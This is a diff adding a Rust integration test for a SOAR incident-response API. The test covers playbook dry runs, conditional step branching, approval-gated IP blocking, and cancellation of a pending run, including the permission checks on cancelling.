+async fn soar_dry_run_conditions_branching_and_cancel_work() {
+    let state = test_state().await;
+    let pool = state.pool.clone();
+    let app = app(state.clone());
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/incidents",
+            Some(json!({
+                "title": "Caso SOAR ramificado",
+                "severity": "alta",
+                "summary": "Prueba dry-run y cancelación"
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let incident_id = json_body(res).await["id"].as_str().unwrap().to_string();
+
+    let steps = json!([
+        {"action": "tag_incident", "args": {"tags": ["soar_dry"]}, "when": {"severity": "alta"}},
+        {"action": "tag_incident", "args": {"tags": ["never"]}, "when": {"severity": "critica"}},
+        {"action": "tag_incident", "args": {"tags": ["branch_ok"]}, "when": {"step_status": {"index": 0, "status": "completed"}}},
+        {"action": "tag_incident", "args": {"tags": ["branch_prev"]}, "when": {"previous_status": "completed"}},
+        {"action": "block_ip", "args": {"ip": "203.0.113.200"}}
+    ]);
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/playbooks",
+            Some(json!({
+                "name": "SOAR ramificado",
+                "trigger_event": "manual",
+                "conditions": {"severity": "alta"},
+                "steps": steps
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let playbook_id = json_body(res).await["id"].as_str().unwrap().to_string();
+
+    // Dry-run: no ejecuta acciones ni persiste ejecución.
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/playbooks/{playbook_id}/run"),
+            Some(json!({"incident_id": incident_id, "dry_run": true})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let dry = json_body(res).await;
+    assert_eq!(dry["dry_run"], true);
+    assert_eq!(dry["status"], "dry_run");
+    assert_eq!(dry["would_run"], 3);
+    assert_eq!(dry["would_require_approval"], 1);
+    assert_eq!(dry["skipped"], 1);
+    assert_eq!(dry["results"][0]["status"], "would_run");
+    assert_eq!(dry["results"][1]["status"], "skipped");
+    assert_eq!(dry["results"][2]["status"], "would_run");
+    assert_eq!(dry["results"][3]["status"], "would_run");
+    assert_eq!(dry["results"][4]["status"], "would_require_approval");
+    let tags: Vec<String> = sqlx::query_scalar("SELECT tags FROM incidents WHERE id = $1")
+        .bind(&incident_id)
+        .fetch_one(&pool)
+        .await
+        .unwrap();
+    assert!(tags.is_empty());
+    let runs: i64 = sqlx::query_scalar(
+        "SELECT COUNT(*) FROM playbook_runs WHERE company_id = 'ACME-001' AND playbook_id = $1",
+    )
+    .bind(&playbook_id)
+    .fetch_one(&pool)
+    .await
+    .unwrap();
+    assert_eq!(runs, 0);
+
+    // Ejecución real: aplica pasos condicionales y deja el bloqueo esperando aprobación.
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/playbooks/{playbook_id}/run"),
+            Some(json!({"incident_id": incident_id})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let run = json_body(res).await;
+    assert_eq!(run["status"], "awaiting_approval");
+    assert_eq!(run["results"][1]["status"], "skipped");
+    assert_eq!(run["results"][2]["status"], "completed");
+    assert_eq!(run["results"][3]["status"], "completed");
+    assert_eq!(run["results"][4]["status"], "pending_approval");
+    let run_id = run["id"].as_str().unwrap().to_string();
+    let tags: Vec<String> = sqlx::query_scalar("SELECT tags FROM incidents WHERE id = $1")
+        .bind(&incident_id)
+        .fetch_one(&pool)
+        .await
+        .unwrap();
+    assert!(tags.contains(&"soar_dry".to_string()));
+    assert!(tags.contains(&"branch_ok".to_string()));
+    assert!(tags.contains(&"branch_prev".to_string()));
+    assert!(!tags.contains(&"never".to_string()));
+
+    // Cancelar ejecución pendiente de aprobación.
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/playbooks/runs/{run_id}/cancel"),
+            Some(json!({})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let cancelled = json_body(res).await;
+    assert_eq!(cancelled["status"], "cancelled");
+    assert_eq!(cancelled["results"][4]["status"], "cancelled");
+    assert_eq!(cancelled["results"][4]["reason"], "run_cancelled");
+
+    // Ya no se puede aprobar ni cancelar de nuevo.
+    let res = app
+        .clone()
+        .oneshot(acme_approver(
+            "POST",
+            &format!("/api/playbooks/runs/{run_id}/approve"),
+            Some(json!({})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::BAD_REQUEST);
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/playbooks/runs/{run_id}/cancel"),
+            Some(json!({})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::BAD_REQUEST);
+    let res = app
+        .clone()
+        .oneshot(global_viewer(
+            "POST",
+            &format!("/api/playbooks/runs/{run_id}/cancel"),
+            Some(json!({})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::FORBIDDEN);
 }
